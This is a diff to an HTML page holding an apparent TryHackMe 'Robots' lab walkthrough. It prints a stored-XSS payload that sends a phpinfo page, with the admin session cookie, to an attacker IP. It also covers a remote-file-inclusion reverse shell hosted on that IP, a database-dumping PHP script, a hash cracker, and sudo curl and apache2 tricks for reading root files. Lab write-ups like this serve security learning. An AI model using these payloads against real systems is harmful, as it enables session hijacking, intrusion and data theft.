@@ -3,17 +3,13 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="description" content="Offensive security writeups, penetration testing labs, and CTF walkthroughs focused on web, network, and privilege escalation techniques.">
-    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe writeups, HackTheBox, CTF, cybersecurity, ethical hacking">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
     <meta name="author" content="Darkstar">
     <meta name="robots" content="index, follow">
-    <meta property="og:title" content="Pentest Writeups & Security Notes">
-    <meta property="og:description" content="Offensive security lab writeups and CTF walkthroughs.">
-    <meta property="og:type" content="website">
-    <meta property="og:url" content="https://th3d4rkst4r.github.io/">
-    <title>Lab name - Writeup</title>
+    <title>Tryhackme - Robots - Walktrough — Darkstar</title>
     <link rel="icon" href="/favicon.svg" type="image/svg+xml">
-    
+
     <script src="../../../assets/js/theme.js"></script>
     <link rel="stylesheet" href="../../../assets/css/writeup.css">
     <link rel="stylesheet" href="../../../assets/css/global.css">
@@ -27,141 +23,127 @@
     <script src="../../../assets/js/writeup.js" defer></script>
 </head>
 <body>
-
+    <!-- Site header is injected by assets/js/nav.js -->
     <main>
         <article class="writeup">
             <div class="lab-header">
-                <h1 class="lab-title">TryHackMe - Robots - Walktrough</h1>
+                <h1 class="lab-title">Tryhackme - Robots - Walktrough</h1>
 
                 <ul class="lab-meta">
-                    <li><strong>Date:</strong> 2026-03-19</li>
-                    <li><strong>Platform:</strong> TryHackMe</li>
-                    <li><strong>Difficulty:</strong> Hard</li>
-                    <li><strong>Lab:</strong> <a href="https://tryhackme.com/room/robots">Open Lab</a></li>
-                    <li><strong>Tags:</strong>
-                        <span class="tag">XSS</span>
-                        <span class="tag">SSH</span>
-                        <span class="tag">Linux</span>
-                        <span class="tag">RFI</span>
-                    </li>
+                    <li><strong>Date</strong> 2026-03-19</li>
+                    <li><strong>Platform</strong> TryHackMe</li>
+                    <li><strong>Difficulty</strong> Hard</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://tryhackme.com/room/robots" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">XSS</span> <span class="tag">SSH</span> <span class="tag">Linux</span> <span class="tag">RFI</span></li>
                 </ul>
             </div>
 
             <section class="writeup-section">
                 <h2 class="section-title">Reconnaissance</h2>
-                <p>I added the target IP to <b>/etc/hosts</b></p>
-                <p>We begin with a full port scan:</p>
-                <img src="images/nmap1.png" class="lab-image zoomable">
 
-                <div class="command-wrapper"><pre><code data-copy-content="sudo nmap -p- robots.thm">└─$ sudo nmap -p- robots.thm</code></pre></div>
+                <p>Lets start with an nmap scan:</p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -sV robots.thm</div>
+    <pre><code data-copy-content="PORT     STATE SERVICE VERSION&#10;22/tcp   open  ssh     OpenSSH 8.9p1 (protocol 2.0)&#10;80/tcp   open  http    Apache httpd 2.4.61&#10;9000/tcp open  http    Apache httpd 2.4.52 ((Ubuntu))&#10;&#10;Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .&#10;Nmap done: 1 IP address (1 host up) scanned in 12.03 seconds">PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.9p1 (protocol 2.0)
+80/tcp   open  http    Apache httpd 2.4.61
+9000/tcp open  http    Apache httpd 2.4.52 ((Ubuntu))
 
-                <p>Next, I performed a version scan to identify running services</p>
-                <img src="images/nmap2.png" class="lab-image zoomable">
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 12.03 seconds</code></pre>
+</div>
             </section>
-
             <section class="writeup-section">
                 <h2 class="section-title">Enumeration</h2>
 
-                <p>Ports <b>80</b> and <b>9000</b> were open and hosting web services.</p><br>
+                <p>Ports <b>80</b> and <b>9000</b> were open and hosting web services.</p>
                 <p>Port 80 returned a forbidden response<br>
-                    Port 9000 displayed the default Apache page<br>
-                    Given the room name robots, I immediately checked:
-                </p>
-                <span class="path">http://robots.thm/robots.txt</span>
-                <img src="images/robots.txt.png" class="lab-image zoomable">
+Port 9000 displayed the default Apache page<br>
+Given the room name robots, I immediately checked:</p>
+                <p><span class="path">http://robots.thm/robots.txt</span></p>
+                <img src="images/robots.txt.png" class="lab-image zoomable" alt="">
                 <p>It revealed multiple hidden paths.</p>
-
                 <p>The last endpoint was accesible</p>
-                <span class="path">http://robots.thm/harm/to/self/</span>
+                <p><span class="path">http://robots.thm/harm/to/self/</span></p>
                 <p>This page contained a registration form.</p>
-
                 <p>I tried to use javascript as username</p>
-                <img src="images/xss.png" class="lab-image zoomable">
-
+                <img src="images/xss.png" class="lab-image zoomable" alt="">
                 <p>It worked, confirming a stored XSS vulnerability.</p>
-                <img src="images/xssSuccess.png" class="lab-image zoomable">
-
-                <p>An admin is actively monitoring new user registrations. The PHPSESSID session cookie currently set is marked HttpOnly, so JavaScript can’t touch it. Fortunately, the phpinfo() page which is only accesible when logged in, is exposed at:
-                </p>
-                <span class="path">http://robots.thm/harm/to/self/server_info.php</span>
+                <img src="images/xssSuccess.png" class="lab-image zoomable" alt="">
+                <p>An admin is actively monitoring new user registrations. The PHPSESSID session cookie currently set is marked HttpOnly, so JavaScript can’t touch it. Fortunately, the phpinfo() page which is only accesible when logged in, is exposed at:</p>
+                <p><span class="path">http://robots.thm/harm/to/self/server_info.php</span></p>
                 <p>The PHPSESSID is exposed in this file. If we fetch it, encode it to base64, and send it to our server, we may be able to hijack the admin’s session.</p>
                 <p>I wrote a JavaScript payload and used it as the username:</p>
-                <pre><code>&lt;script&gt;fetch('/harm/to/self/server_info.php').then(response =&gt; response.text()).then(data =&gt; {fetch("http://192.168.169.133:8000/" + btoa(data));});&lt;/script&gt;</code></pre>
-
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="&lt;script&gt;fetch('/harm/to/self/server_info.php').then(response =&gt; response.text()).then(data =&gt; {fetch(&quot;http://192.168.169.133:8000/&quot; + btoa(data));});&lt;/script&gt;">&lt;script&gt;fetch('/harm/to/self/server_info.php').then(response =&gt; response.text()).then(data =&gt; {fetch(&quot;http://192.168.169.133:8000/&quot; + btoa(data));});&lt;/script&gt;</code></pre>
+</div>
                 <p>Started a netcat listener on port 8000 and send the output to a file</p>
-                <div class="command-wrapper"><pre><code data-copy-content="nc -nvlp 8000 > output">└─$ nc -nvlp 8000 > output</code></pre></div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nc -nvlp 8000 &gt; output">└─$ nc -nvlp 8000 &gt; output</code></pre>
+</div>
                 <p>When the admin executed my code, the content of phpinfo was send to netcat<br>
-                    I then decoded the base64 stored in <b>output</b><br>
-                    Note that you have to remove some http headers in order to decode<br>
-                </p>
-                <div class="command-wrapper"><pre><code data-copy-content="cat output | base64 -d | grep PHPSESSID">└─$ cat output | base64 -d | grep PHPSESSID</code></pre></div>
-
-                <img src="images/SSID.png" class="lab-image zoomable">
+I then decoded the base64 stored in <b>output</b><br>
+Note that you have to remove some http headers in order to decode<br></p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="cat output | base64 -d | grep PHPSESSID">└─$ cat output | base64 -d | grep PHPSESSID</code></pre>
+</div>
+                <img src="images/SSID.png" class="lab-image zoomable" alt="">
                 <p>We can now hijack the admin's session by replacing our PHPSESSID with theirs</p>
-
-                <p>I scanned <b>http://robots.thm/harm/to/self/</b> with gobuster: </p>
-                <img src="images/admin.php.png" class="lab-image zoomable">
-
+                <p>I scanned <b>http://robots.thm/harm/to/self/</b> with gobuster:</p>
+                <img src="images/admin.php.png" class="lab-image zoomable" alt="">
                 <p>Inspecting admin.php reveals the following:</p>
-                <img src="images/testurl.png" class="lab-image zoomable">
+                <img src="images/testurl.png" class="lab-image zoomable" alt="">
             </section>
-
             <section class="writeup-section">
-            <h2 class="section-title">Exploitation</h2>
+                <h2 class="section-title">Exploitation</h2>
 
-            <p>
-            After some manual probing, I uploaded a PHP reverse shell.<br>
-            I hosted it locally on port 7000.<br>
-            A netcat listener was running on port 4444.<br>
-            Then I uploaded the following file:
-            </p>
-
-            <span class="path">http://192.168.169.133:7000/php-reverse-shell.php</span>
-
-            <p>Reverse shell achieved:</p>
-            <img src="images/reverseShell.png" class="lab-image zoomable">
-
-            <p>This is a classic RFI vulnerability</p>
-
-            <p>To stabilize the session, I tried:</p>
-            <pre><code>python3 -c "import pty; pty.spawn('/bin/bash')"</code></pre>
-
-            <p>Python was unavailable, likely because this is a Docker container, as shown in phpinfo():</p>
-            <img src="images/dockerinfo.png" class="lab-image zoomable">
-
-            <p>Further inspection revealed <b>config.php:</b></p>
-            <span class="path">/var/www/html/harm/to/self/config.php</span>
-
-            <p>This exposed database credentials. I reused them to build a PHP script that dumps all databases, and uploaded it using the same method as the reverse shell.</p>
-<details class="code-block">
+                <p>After some manual probing, I uploaded a PHP reverse shell.<br>
+I hosted it locally on port 7000.<br>
+A netcat listener was running on port 4444.<br>
+Then I uploaded the following file:</p>
+                <p><span class="path">http://192.168.169.133:7000/php-reverse-shell.php</span></p>
+                <p>Reverse shell achieved:</p>
+                <img src="images/reverseShell.png" class="lab-image zoomable" alt="">
+                <p>This is a classic RFI vulnerability</p>
+                <p>To stabilize the session, I tried:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="python3 -c &quot;import pty; pty.spawn('/bin/bash')&quot;">python3 -c &quot;import pty; pty.spawn('/bin/bash')&quot;</code></pre>
+</div>
+                <p>Python was unavailable, likely because this is a Docker container, as shown in phpinfo():</p>
+                <img src="images/dockerinfo.png" class="lab-image zoomable" alt="">
+                <p>Further inspection revealed <b>config.php:</b></p>
+                <p><span class="path">/var/www/html/harm/to/self/config.php</span></p>
+                <p>This exposed database credentials. I reused them to build a PHP script that dumps all databases, and uploaded it using the same method as the reverse shell.</p>
+                <details class="code-block">
 <summary>Database extractor (PHP)</summary>
 <pre><code>&lt;?php
 try {
     $pdo = new PDO("mysql:host=db", "robots", "PASSWORD_HERE");
-    $pdo->setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);
+    $pdo-&gt;setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);
 
     echo "&lt;h1&gt;Databases&lt;/h1&gt;";
 
-    $databases = $pdo->query("SHOW DATABASES")->fetchAll(PDO::FETCH_COLUMN);
+    $databases = $pdo-&gt;query("SHOW DATABASES")-&gt;fetchAll(PDO::FETCH_COLUMN);
 
     foreach ($databases as $db) {
         if (in_array($db, ['information_schema', 'performance_schema'])) {
             continue;
         }
 
-        echo "&lt;h2>Database: $db&lt;/h2&gt;";
+        echo "&lt;h2&gt;Database: $db&lt;/h2&gt;";
 
         // Select DB
-        $pdo->exec("USE `$db`");
+        $pdo-&gt;exec("USE `$db`");
 
-        $tables = $pdo->query("SHOW TABLES")->fetchAll(PDO::FETCH_COLUMN);
+        $tables = $pdo-&gt;query("SHOW TABLES")-&gt;fetchAll(PDO::FETCH_COLUMN);
 
         foreach ($tables as $table) {
             echo "&lt;h3&gt;Table: $table&lt;/h3&gt;";
 
             try {
-                $stmt = $pdo->query("SELECT * FROM `$table`");
-                $rows = $stmt->fetchAll(PDO::FETCH_ASSOC);
+                $stmt = $pdo-&gt;query("SELECT * FROM `$table`");
+                $rows = $stmt-&gt;fetchAll(PDO::FETCH_ASSOC);
 
                 if (!$rows) {
                     echo "No data&lt;br&gt;";
@@ -175,22 +157,20 @@ try {
                 }
 
             } catch (Exception $e) {
-                echo "Error reading table: " . $e->getMessage() . "&lt;br&gt;";
+                echo "Error reading table: " . $e-&gt;getMessage() . "&lt;br&gt;";
             }
         }
     }
 } catch (PDOException $e) {
-    echo "Connection failed: " . $e->getMessage();
+    echo "Connection failed: " . $e-&gt;getMessage();
 }
 ?&gt;
 </code></pre>
 </details>
                 <p>This revealed a new user:</p>
-                <img src="images/newuserHash.png" class="lab-image zoomable">
-
+                <img src="images/newuserHash.png" class="lab-image zoomable" alt="">
                 <p>After writing a script to crack the hash, I got no results.<br>
-                So I attempted double hashing and wrote the following script:</p>
-
+So I attempted double hashing and wrote the following script:</p>
                 <details class="code-block">
 <summary>Password Cracker (BASH)</summary>
 <pre><code>#!/bin/bash
@@ -218,41 +198,46 @@ days=$(date -d "$year-$month-01 +1 month -1 day" +%d)
 done
 </code></pre>
 </details>
-            <p>I successfully retrieved the password using the script:</p>
-            <img src="images/crackedHash.png" class="lab-image zoomable">
-
-            <p>With the recovered password, I was able to log into the SSH server:</p>
-            <img src="images/sshLogin.png" class="lab-image zoomable">
-            <div class="command-wrapper"><pre><code data-copy-content="ssh rgiskard@robots.thm">└─$ ssh rgiskard@robots.thm</code></pre></div>
-
-            <p>I found three users on the system:</p>
-            <ul>
+                <p>I successfully retrieved the password using the script:</p>
+                <img src="images/crackedHash.png" class="lab-image zoomable" alt="">
+                <p>With the recovered password, I was able to log into the SSH server:</p>
+                <img src="images/sshLogin.png" class="lab-image zoomable" alt="">
+                <div class="command-wrapper">
+    <pre><code data-copy-content="ssh rgiskard@robots.thm">└─$ ssh rgiskard@robots.thm</code></pre>
+</div>
+                <p>I found three users on the system:</p>
+                <ul>
                 <li>dolivaw</li>
                 <li>rgiskard</li>
                 <li>vagrant</li>
             </ul>
-
-            <p>No flag was found in the <b>rgiskard</b> directory.</p>
-            <p>A quick <b>sudo -l</b> revealed my current privileges:</p>
-            <img src="images/sudominl.png" class="lab-image zoomable">
-
-            <p>We can execute curl as user <b>dolivaw</b> although it is limited to 127.0.0.1</p>
-            <p>After some trial and error I crafted the following curl command:</p>
-            <pre><code>sudo -u dolivaw /usr/bin/curl 127.0.0.1/ -K /tmp/read</code></pre>
-
-            <p>To make the command work, I created the following file:</p>
-            <pre><code>nano /tmp/read</code></pre>
-            <p>Then I added this line:</p>
-            <span class="path">url = "file:///home/dolivaw/user.txt"</span>
-
-            <p>And upon executing:</p>
-            <img src="images/firstflag.png" class="lab-image zoomable">
-
-            <p>Ultimately I want to login as user <b>dolivaw</b>. So I executed the following chain of commands:</p>
-            <div class="command-wrapper"><pre><code data-copy-content="cd /tmp && ssh-keygen -t rsa -b 4096">cd /tmp && ssh-keygen -t rsa -b 4096</code></pre></div>
-            <div class="command-wrapper"><pre><code data-copy-content="cat id_rsa.pub > authorized_keys">cat id_rsa.pub > authorized_keys</code></pre></div>
-            <div class="command-wrapper"><pre><code data-copy-content="sudo -u dolivaw /usr/bin/curl 127.0.0.1/ file:///tmp/authorized_keys -o /home/dolivaw/.ssh/authorized_keys">sudo -u dolivaw /usr/bin/curl 127.0.0.1/ file:///tmp/authorized_keys -o /home/dolivaw/.ssh/authorized_keys</code></pre></div>
-            <details class="command-explanation">
+                <p>No flag was found in the <b>rgiskard</b> directory.</p>
+                <p>A quick <b>sudo -l</b> revealed my current privileges:</p>
+                <img src="images/sudominl.png" class="lab-image zoomable" alt="">
+                <p>We can execute curl as user <b>dolivaw</b> although it is limited to 127.0.0.1</p>
+                <p>After some trial and error I crafted the following curl command:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="sudo -u dolivaw /usr/bin/curl 127.0.0.1/ -K /tmp/read">sudo -u dolivaw /usr/bin/curl 127.0.0.1/ -K /tmp/read</code></pre>
+</div>
+                <p>To make the command work, I created the following file:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="nano /tmp/read">nano /tmp/read</code></pre>
+</div>
+                <p>Then I added this line:</p>
+                <p><span class="path">url = "file:///home/dolivaw/user.txt"</span></p>
+                <p>And upon executing:</p>
+                <img src="images/firstflag.png" class="lab-image zoomable" alt="">
+                <p>Ultimately I want to login as user <b>dolivaw</b>. So I executed the following chain of commands:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="cd /tmp &amp;&amp; ssh-keygen -t rsa -b 4096">cd /tmp &amp;&amp; ssh-keygen -t rsa -b 4096</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="cat id_rsa.pub &gt; authorized_keys">cat id_rsa.pub &gt; authorized_keys</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="sudo -u dolivaw /usr/bin/curl 127.0.0.1/ file:///tmp/authorized_keys -o /home/dolivaw/.ssh/authorized_keys">sudo -u dolivaw /usr/bin/curl 127.0.0.1/ file:///tmp/authorized_keys -o /home/dolivaw/.ssh/authorized_keys</code></pre>
+</div>
+                <details class="command-explanation">
                 <summary>What this command does</summary>
 
                 <ul>
@@ -274,32 +259,33 @@ done
                     enabling passwordless SSH authentication for the target user.
                 </p>
             </details>
-            <br>
-            <div class="command-wrapper"><pre><code data-copy-content="python3 -m http.server 8080">python3 -m http.server 8080</code></pre></div>
-
-            <p>On the attack box, I ran:</p>
-            <div class="command-wrapper"><pre><code data-copy-content="wget robots.thm:8080/id_rsa">└─$ wget robots.thm:8080/id_rsa</code></pre></div>
-
-            <p>Then I logged in as <b>dolivaw</b>:</p>
-            <pre><code>└─$ chmod 600 id_rsa && ssh -i id_rsa dolivaw@robots.thm</code></pre>
-
-            <p>This granted access as <b>dolivaw</b>:</p>
-            <img src="images/dolivawssh.png" class="lab-image zoomable">
-
-            <p>First step was checking privileges:</p>
-            <img src="images/sudominldolivaw.png" class="lab-image zoomable">
-
-            <p><b>apache2</b> can be run as root without a password. Since it doesn’t properly expose file contents and instead leaks data through error output, I crafted a command to extract the root flag:</p>
-
-            <div class="command-wrapper"><pre><code data-copy-content="sudo /usr/sbin/apache2 -C 'Define APACHE_RUN_DIR /' -C 'Include /root/root.txt'">sudo /usr/sbin/apache2 -C 'Define APACHE_RUN_DIR /' -C 'Include /root/root.txt'</code></pre></div>
-            <p>And with success:</p>
-            <img src="images/rootflag.png" class="lab-image zoomable">
-        </section>
-        <p>That's it, we got the root flag.</p>
-        <p>Thank you for reading.<br>I hope you learned something new today.</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="python3 -m http.server 8080">python3 -m http.server 8080</code></pre>
+</div>
+                <p>On the attack box, I ran:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="wget robots.thm:8080/id_rsa">└─$ wget robots.thm:8080/id_rsa</code></pre>
+</div>
+                <p>Then I logged in as <b>dolivaw</b>:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="└─$ chmod 600 id_rsa &amp;&amp; ssh -i id_rsa dolivaw@robots.thm">└─$ chmod 600 id_rsa &amp;&amp; ssh -i id_rsa dolivaw@robots.thm</code></pre>
+</div>
+                <p>This granted access as <b>dolivaw</b>:</p>
+                <img src="images/dolivawssh.png" class="lab-image zoomable" alt="">
+                <p>First step was checking privileges:</p>
+                <img src="images/sudominldolivaw.png" class="lab-image zoomable" alt="">
+                <p><b>apache2</b> can be run as root without a password. Since it doesn’t properly expose file contents and instead leaks data through error output, I crafted a command to extract the root flag:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="sudo /usr/sbin/apache2 -C 'Define APACHE_RUN_DIR /' -C 'Include /root/root.txt'">sudo /usr/sbin/apache2 -C 'Define APACHE_RUN_DIR /' -C 'Include /root/root.txt'</code></pre>
+</div>
+                <p>And with success:</p>
+                <img src="images/rootflag.png" class="lab-image zoomable" alt="">
+                <p>That's it, we got the root flag.</p>
+                <p>Thank you for reading.<br>I hope you learned something new today.</p>
+            </section>
         </article>
     </main>
-    
+
     <footer>
         Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
     </footer>
